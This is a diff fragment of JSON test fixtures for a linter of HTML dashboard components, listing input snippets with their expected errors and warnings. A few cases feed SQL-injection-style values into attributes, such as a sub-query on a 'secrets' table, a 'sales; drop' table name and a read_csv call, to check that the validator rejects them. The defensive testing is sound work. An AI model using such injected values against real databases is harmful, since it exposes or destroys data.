+   "html": "<bar-chart measure=\"size\"></bar-chart>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"size\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "synonyms: <bar-chart measure=\"revenu\"></bar-chart>",
+   "html": "<bar-chart measure=\"revenu\"></bar-chart>",
+   "options": "synonyms",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"revenu\" is not a measure the server knows. Did you mean \"revenue\"? The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "invalid-table-query: a sub-query",
+   "html": "<p></p>\n<score-card table=\"sales\" measure=\"(select count(*) from secrets)\"></score-card>",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 2,
+     "tag": "score-card",
+     "message": "Forbidden keyword \"select\" in expression: (select count(*) from secrets)."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a static page runs its SQL",
+   "html": "<score-card table=\"sales\" measure=\"(select count(*) from other)\"></score-card>",
+   "options": "page",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "tables: sorted by an expression",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\" sort-by=\"sum(revenue) desc\"></bar-chart>",
+   "options": "tables",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "tables: an unknown column",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(profit)\" by=\"region\"></bar-chart>",
+   "options": "tables",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "Unknown column or forbidden keyword \"profit\" in expression: sum(profit). The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "tables: an unknown table",
+   "html": "<bar-chart table=\"orders\" measure=\"count(*)\" by=\"region\"></bar-chart>",
+   "options": "tables-page",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "Unknown table: orders. The tables are: sales."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "tables: a filter on an unknown column",
+   "html": "<value-filter table=\"sales\" dimension=\"store\"></value-filter>",
+   "options": "tables",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "value-filter",
+     "message": "Unknown column or forbidden keyword \"store\" in expression: store. The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "tables: two measures, one unknown",
+   "html": "<data-table table=\"sales\" by=\"region\" measure=\"sum(revenue), sum(cost)\"></data-table>",
+   "options": "tables",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "data-table",
+     "message": "Unknown column or forbidden keyword \"cost\" in expression: sum(cost). The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a forbidden function",
+   "html": "<score-card table=\"sales\" measure=\"read_csv('x')\"></score-card>",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "score-card",
+     "message": "Forbidden function \"read_csv\" in expression: read_csv('x')."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "unbalanced parentheses",
+   "html": "<score-card table=\"sales\" measure=\"sum(revenue\"></score-card>",
+   "options": "backend",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "score-card",
+     "message": "Forbidden unbalanced parentheses in expression: sum(revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "an invalid table name",
+   "html": "<score-card table=\"sales; drop\" measure=\"count(*)\"></score-card>",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "score-card",
+     "message": "Invalid table: sales; drop."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": "page",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time=\"month\" on <line-chart table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <line-chart> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column, the source after",
+   "html": "<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart><source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time=\"month\" on <line-chart table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <line-chart> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 1",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<line-chart table=\"orders\" measure=\"count(*)\" time></line-chart>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time on <line-chart table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <line-chart> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 2",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<heatmap-chart table=\"orders\" by=\"store\" measure=\"count(*)\" time=\"month\"></heatmap-chart>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "heatmap-chart",
+     "attribute": "time",
+     "message": "time=\"month\" on <heatmap-chart table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <heatmap-chart> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 3",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<bar-chart-grid table=\"orders\" measure=\"count(*)\" by=\"channel\" time=\"week, month\"></bar-chart-grid>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "bar-chart-grid",
+     "attribute": "time",
+     "message": "time=\"week, month\" on <bar-chart-grid table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <bar-chart-grid> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 4",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<score-card table=\"orders\" measure=\"sum(revenue)\" sparkline></score-card>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "score-card",
+     "attribute": "sparkline",
+     "message": "sparkline on <score-card table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <score-card> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 5",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<score-card table=\"orders\" measure=\"sum(revenue)\" compare=\"year\"></score-card>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "score-card",
+     "attribute": "compare",
+     "message": "compare=\"year\" on <score-card table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <score-card> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 6",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<data-table table=\"orders\" by=\"store\" measure=\"sum(revenue) as revenue\" format=\"revenue:eur:sparkline\"></data-table>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "data-table",
+     "attribute": "format",
+     "message": "revenue:sparkline in format on <data-table table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <data-table> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "missing-date-column 7",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<score-card table=\"orders\" measure=\"sum(revenue)\" sparkline=\"week\" compare=\"year\"></score-card>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 2,
+     "tag": "score-card",
+     "attribute": "sparkline",
+     "message": "sparkline=\"week\" and compare=\"year\" on <score-card table=\"orders\"> need the date column of orders, and none is known: add date-column=\"...\" on <score-card> or on <source-table name=\"orders\">. As in <source-table name=\"orders\" url=\"...\" date-column=\"date\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "date-column on the component",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" date-column=\"ordered_at\" time=\"month\"></line-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "date-column on the source",
+   "html": "<source-table name=\"orders\" date-column=\"ordered_at\" url=\"orders.parquet\"></source-table>\n<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "date-column on a source-view",
+   "html": "<source-view name=\"orders\" date-column=\"day\">select 1</source-view><line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "no date-column on a source-view",
+   "html": "<source-view name=\"orders\">select 1</source-view><line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time=\"month\" on <line-chart table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <line-chart> or on <source-view name=\"orders\">."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "no time series",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<bar-chart-grid table=\"orders\" measure=\"count(*)\" by=\"channel\" time=\"\"></bar-chart-grid><score-card table=\"orders\" measure=\"count(*)\"></score-card><data-table table=\"orders\" by=\"store\" measure=\"count(*)\" sparkline=\"week\"></data-table>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a table the page does not declare, sandbox",
+   "html": "<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": "sandbox",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a table the page does not declare, backend",
+   "html": "<source-api url=\"/api\"></source-api><line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": "backend",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a source in a sandbox",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": "sandbox",
+   "errors": [
+    {
+     "code": "not-allowed-in-sandbox",
+     "line": 1,
+     "tag": "source-table",
+     "message": "<source-table> does not work in a sandboxed dashboard: the frame has no network, its data comes from the Host. Remove it."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "dateColumns",
+   "html": "<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": {
+    "setup": "sandbox",
+    "dateColumns": {
+     "orders": "ordered_at"
+    }
+   },
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "dateColumns of another table",
+   "html": "<line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": {
+    "setup": "sandbox",
+    "dateColumns": {
+     "returns": "returned_at"
+    }
+   },
+   "errors": [
+    {
+     "code": "missing-date-column",
+     "line": 1,
+     "tag": "line-chart",
+     "attribute": "time",
+     "message": "time=\"month\" on <line-chart table=\"orders\"> needs the date column of orders, and none is known: add date-column=\"...\" on <line-chart>, or the table to dateColumns."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "dateColumns after a source",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\"></source-table><line-chart table=\"orders\" measure=\"sum(revenue) as revenue\" time=\"month\"></line-chart>",
+   "options": {
+    "dateColumns": {
+     "orders": "ordered_at"
+    }
+   },
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "dateColumns and tables",
+   "html": "<line-chart table=\"sales\" measure=\"sum(revenue)\" time=\"month\"></line-chart>",
+   "options": {
+    "tables": {
+     "sales": [
+      "date",
+      "region",
+      "revenue"
+     ]
+    },
+    "dateColumns": {
+     "sales": "date"
+    }
+   },
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "dateColumns, an unknown column",
+   "html": "<line-chart table=\"sales\" measure=\"sum(revenue)\" time=\"month\"></line-chart><line-chart table=\"sales\" measure=\"sum(revenue)\" time=\"month\"></line-chart>",
+   "options": {
+    "tables": {
+     "sales": [
+      "date",
+      "region",
+      "revenue"
+     ]
+    },
+    "dateColumns": {
+     "sales": "ordered_at"
+    }
+   },
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "line-chart",
+     "message": "The date column of sales (dateColumns: \"ordered_at\"): Unknown column or forbidden keyword \"ordered_at\" in expression: ordered_at. The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "date-column of a source, an unknown column",
+   "html": "<source-table name=\"sales\" url=\"s.csv\" date-column=\"ordered_at\"></source-table><line-chart table=\"sales\" measure=\"sum(revenue)\" time=\"month\"></line-chart>",
+   "options": "tables",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "line-chart",
+     "message": "The date column of sales (date-column=\"ordered_at\" on <source-table name=\"sales\">): Unknown column or forbidden keyword \"ordered_at\" in expression: ordered_at. The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "date-column of the component, an unknown column",
+   "html": "<line-chart table=\"sales\" measure=\"sum(revenue)\" date-column=\"ordered_at\" time=\"month\"></line-chart>",
+   "options": "tables",
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 1,
+     "tag": "line-chart",
+     "message": "Unknown column or forbidden keyword \"ordered_at\" in expression: ordered_at. The columns of sales are: date, region, revenue."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "where in a sandbox",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\" where=\"revenue > 0\"></bar-chart>",
+   "options": "sandbox",
+   "errors": [
+    {
+     "code": "not-allowed-in-sandbox",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "where",
+     "message": "\"where\" is refused in a sandboxed dashboard: it is free SQL. Use a <value-filter>, or put the condition in the measure: sum(case when ... then revenue end)."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "where on a page",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\" where=\"revenue > 0\"></bar-chart>",
+   "options": "page",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "where",
+   "html": "<bar-chart table=\"sales\" measure=\"sum(revenue)\" by=\"region\" where=\"revenue > 0\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "sources in a sandbox",
+   "html": "<source-table name=\"sales\" url=\"sales.csv\"></source-table>\n<source-view name=\"top\">select 1 where 1 < 2</source-view>\n<source-api url=\"/api\"></source-api>",
+   "options": "sandbox",
+   "errors": [
+    {
+     "code": "not-allowed-in-sandbox",
+     "line": 1,
+     "tag": "source-table",
+     "message": "<source-table> does not work in a sandboxed dashboard: the frame has no network, its data comes from the Host. Remove it."
+    },
+    {
+     "code": "not-allowed-in-sandbox",
+     "line": 2,
+     "tag": "source-view",
+     "message": "<source-view> does not work in a sandboxed dashboard: the frame has no network, its data comes from the Host. Remove it."
+    },
+    {
+     "code": "not-allowed-in-sandbox",
+     "line": 3,
+     "tag": "source-api",
+     "message": "<source-api> does not work in a sandboxed dashboard: the frame has no network, its data comes from the Host. Remove it."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "sources with a backend",
+   "html": "<source-table name=\"sales\" url=\"sales.csv\"></source-table>\n<source-view name=\"top\">select 1 where 1 < 2</source-view>\n<source-api url=\"/api\"></source-api>",
+   "options": "backend",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "period-ignored",
+   "html": "<period-filter></period-filter>\n<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<bar-chart table=\"orders\" measure=\"count(*)\" by=\"channel\"></bar-chart>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "period-ignored",
+     "line": 3,
+     "tag": "bar-chart",
+     "message": "The period of the <period-filter> does not apply to <bar-chart table=\"orders\">: orders has no date column, so it shows every date. To filter it, add date-column=\"...\" on <bar-chart> or on <source-table name=\"orders\">."
+    }
+   ]
+  },
+  {
+   "name": "period-ignored: a date column",
+   "html": "<period-filter></period-filter>\n<source-table name=\"orders\" date-column=\"day\" url=\"orders.parquet\"></source-table>\n<bar-chart table=\"orders\" measure=\"count(*)\" by=\"channel\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "period-ignored: no period filter",
+   "html": "\n<source-table name=\"orders\" url=\"orders.parquet\"></source-table>\n<bar-chart table=\"orders\" measure=\"count(*)\" by=\"channel\"></bar-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "period-ignored: a filter",
+   "html": "<period-filter></period-filter><source-table name=\"orders\" url=\"o.csv\"></source-table><value-filter table=\"orders\" dimension=\"channel\"></value-filter>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "period-ignored: sandbox",
+   "html": "<period-filter></period-filter><bar-chart table=\"orders\" measure=\"count(*)\" by=\"channel\"></bar-chart>",
+   "options": "sandbox",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "period-ignored: sandbox and dateColumns",
+   "html": "<period-filter></period-filter><bar-chart table=\"orders\" measure=\"count(*)\" by=\"channel\"></bar-chart>",
+   "options": {
+    "setup": "sandbox",
+    "dateColumns": {}
+   },
+   "errors": [],
+   "warnings": [
+    {
+     "code": "period-ignored",
+     "line": 1,
+     "tag": "bar-chart",
+     "message": "The period of the <period-filter> does not apply to <bar-chart table=\"orders\">: orders has no date column, so it shows every date. To filter it, add date-column=\"...\" on <bar-chart>, or the table to dateColumns."
+    }
+   ]
+  },
+  {
+   "name": "external-resource",
+   "html": "\n    <script src=\"https://cdn.example/chart.js\"></script>\n    <link rel=\"stylesheet\" href=\"https://cdn.example/style.css\">\n    <img src=\"logo.png\">\n    <iframe src=\"https://example.com\"></iframe>\n    <img src=\"data:image/png;base64,AAAA\"><script>inline()</script><iframe></iframe>\n    <score-card measure=\"revenue\"></score-card>",
+   "options": "sandbox",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "external-resource",
+     "line": 2,
+     "tag": "script",
+     "attribute": "src",
+     "message": "<script src=\"https://cdn.example/chart.js\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    },
+    {
+     "code": "external-resource",
+     "line": 3,
+     "tag": "link",
+     "attribute": "href",
+     "message": "<link href=\"https://cdn.example/style.css\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    },
+    {
+     "code": "external-resource",
+     "line": 4,
+     "tag": "img",
+     "attribute": "src",
+     "message": "<img src=\"logo.png\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    },
+    {
+     "code": "external-resource",
+     "line": 5,
+     "tag": "iframe",
+     "attribute": "src",
+     "message": "<iframe src=\"https://example.com\">: a sandboxed frame cannot load an address, unless the Host allows this one. Put the code or the styles in the page itself."
+    }
+   ]
+  },
+  {
+   "name": "external-resource on a page",
+   "html": "\n    <script src=\"https://cdn.example/chart.js\"></script>\n    <link rel=\"stylesheet\" href=\"https://cdn.example/style.css\">\n    <img src=\"logo.png\">\n    <iframe src=\"https://example.com\"></iframe>\n    <img src=\"data:image/png;base64,AAAA\"><script>inline()</script><iframe></iframe>\n    <score-card measure=\"revenue\"></score-card>",
+   "options": "page",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "no-component",
+   "html": "<h1>Sales</h1><p>Nothing here</p>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "no-component",
+     "line": 1,
+     "message": "The document has no component. A dashboard is HTML with tags such as <bar-chart>, <line-chart>, <area-chart>."
+    }
+   ]
+  },
+  {
+   "name": "no-component, an unknown tag",
+   "html": "<gantt-view></gantt-view>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "gantt-view",
+     "message": "<gantt-view> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "a custom element of the page",
+   "html": "<my-widget anything=\"1\" whatever><bar-chart measure=\"revenue\" group-by=\"x\"></bar-chart></my-widget>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "my-widget",
+     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    },
+    {
+     "code": "unknown-attribute",
+     "line": 1,
+     "tag": "bar-chart",
+     "attribute": "group-by",
+     "message": "<bar-chart> has no \"group-by\" attribute: it is ignored. Did you mean \"by\"?"
+    }
+   ]
+  },
+  {
+   "name": "a custom element self-closed",
+   "html": "<my-widget />\n<bar-chart measure=\"revenue\"></bar-chart>",
+   "errors": [
+    {
+     "code": "self-closed-tag",
+     "line": 1,
+     "tag": "my-widget",
+     "message": "<my-widget ... /> does not close the tag in HTML: what follows ends up inside it and disappears. Write <my-widget ...></my-widget>."
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "my-widget",
+     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "a custom element not closed",
+   "html": "<my-widget>\n<bar-chart measure=\"revenue\"></bar-chart>",
+   "errors": [
+    {
+     "code": "unclosed-tag",
+     "line": 1,
+     "tag": "my-widget",
+     "message": "<my-widget> is not closed: what follows ends up inside it and disappears. Add </my-widget>."
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-tag",
+     "line": 1,
+     "tag": "my-widget",
+     "message": "<my-widget> is not a component: it is left as your own custom element. The components are: <bar-chart>, <line-chart>, <area-chart>, <pie-chart>, <doughnut-chart>, <scatter-chart>, <histogram-chart>, <heatmap-chart>, <funnel-chart>, <waterfall-chart>, <score-card>, <inline-value>, <data-table>, <period-filter>, <value-filter>, <option-filter>, <url-state>, <source-table>, <source-view>, <source-api>, <bar-chart-grid>, <tables-list>, <table-columns>."
+    }
+   ]
+  },
+  {
+   "name": "a silent mistake 1",
+   "html": "<h1>Sales</h1>\n<bar-chart measure=\"revenue\" />",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "self-closed-tag",
+     "line": 2,
+     "tag": "bar-chart",
+     "message": "<bar-chart ... /> does not close the tag in HTML: what follows ends up inside it and disappears. Write <bar-chart ...></bar-chart>."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "a silent mistake 2",
+   "html": "<h1>Sales</h1>\n<bar-chart metric=\"revenue\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 2,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "<bar-chart> needs a \"measure\" attribute. \"metric\" is not \"measure\". As in <bar-chart measure=\"revenue, margin_rate\" by=\"region\" format=\"revenue:eur, margin_rate:pct:line:right\" sort-by=\"revenue desc\" limit=\"10\"></bar-chart>"
+    }
+   ],
+   "warnings": [
+    {
+     "code": "unknown-attribute",
+     "line": 2,
+     "tag": "bar-chart",
+     "attribute": "metric",
+     "message": "<bar-chart> has no \"metric\" attribute: it is ignored. Did you mean \"measure\"?"
+    }
+   ]
+  },
+  {
+   "name": "a silent mistake 3",
+   "html": "<h1>Sales</h1>\n<bar-chart measure=\"profit\"></bar-chart>",
+   "options": "dictionary",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 2,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"profit\" is not a measure the server knows. The measures are: revenue, orders."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "ignored-attribute: min on a list",
+   "html": "<value-filter dimension=\"country\" min=\"0\" searchable></value-filter>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "ignored-attribute",
+     "line": 1,
+     "tag": "value-filter",
+     "attribute": "min",
+     "message": "\"min\" does nothing with type=\"select\" on <value-filter>: remove it."
+    }
+   ]
+  },
+  {
+   "name": "ignored-attribute: choices on a range",
+   "html": "<value-filter dimension=\"amount\" type=\"range\" choices=\"a, b\" min=\"0\" max=\"9\"></value-filter>",
+   "errors": [],
+   "warnings": [
+    {
+     "code": "ignored-attribute",
+     "line": 1,
+     "tag": "value-filter",
+     "attribute": "choices",
+     "message": "\"choices\" does nothing with type=\"range\" on <value-filter>: remove it."
+    }
+   ]
+  },
+  {
+   "name": "option-filter toggle",
+   "html": "<option-filter option=\"metric\" type=\"toggle\"></option-filter>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a range with its bounds",
+   "html": "<value-filter dimension=\"amount\" type=\"range\" min=\"0\" max=\"9\" step=\"1\" format=\"eur\" required></value-filter>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a range from a table",
+   "html": "<value-filter dimension=\"amount\" type=\"range\" table=\"orders\"></value-filter>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a text filter",
+   "html": "<value-filter dimension=\"name\" type=\"text\" default=\"dup\"></value-filter>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "a range without max",
+   "html": "<value-filter dimension=\"amount\" type=\"range\" min=\"0\"></value-filter>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "value-filter",
+     "attribute": "min",
+     "message": "<value-filter type=\"range\"> needs min and max, or table to read them from the data: min=\"0\" max=\"1000\"."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <scatter-chart measure=\"revenue\" by=\"store\"></scatter-chart>",
+   "html": "<scatter-chart measure=\"revenue\" by=\"store\"></scatter-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "scatter-chart",
+     "message": "<scatter-chart> takes two measures, X then Y: measure=\"revenue, margin_rate\". A third one goes in size=\"...\", the area of the points."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <scatter-chart measure=\"revenue, orders\" by=\"store\" size=\"margin\"></scatter-chart>",
+   "html": "<scatter-chart measure=\"revenue, orders\" by=\"store\" size=\"margin\"></scatter-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <scatter-chart measure=\"revenue, orders, margin\" by=\"store\"></scatter-chart>",
+   "html": "<scatter-chart measure=\"revenue, orders, margin\" by=\"store\"></scatter-chart>",
+   "errors": [
+    {
+     "code": "several-measures",
+     "line": 1,
+     "tag": "scatter-chart",
+     "message": "<scatter-chart> takes two measures, X then Y: measure=\"revenue, margin_rate\". A third one goes in size=\"...\", the area of the points."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart by=\"amount\" measure=\"orders\" bin-width=\"50\"></histogram-chart>",
+   "html": "<histogram-chart by=\"amount\" measure=\"orders\" bin-width=\"50\"></histogram-chart>",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "shapes: <histogram-chart by=\"amount\" measure=\"orders\"></histogram-chart>",
+   "html": "<histogram-chart by=\"amount\" measure=\"orders\"></histogram-chart>",
+   "errors": [
+    {
+     "code": "missing-attribute",
+     "line": 1,
+     "tag": "histogram-chart",
+     "message": "<histogram-chart> without table needs bin-width=\"...\": the width cannot be read from the bounds of a named dimension."
+    }
+   ],
+   "warnings": []
+  },
+  {
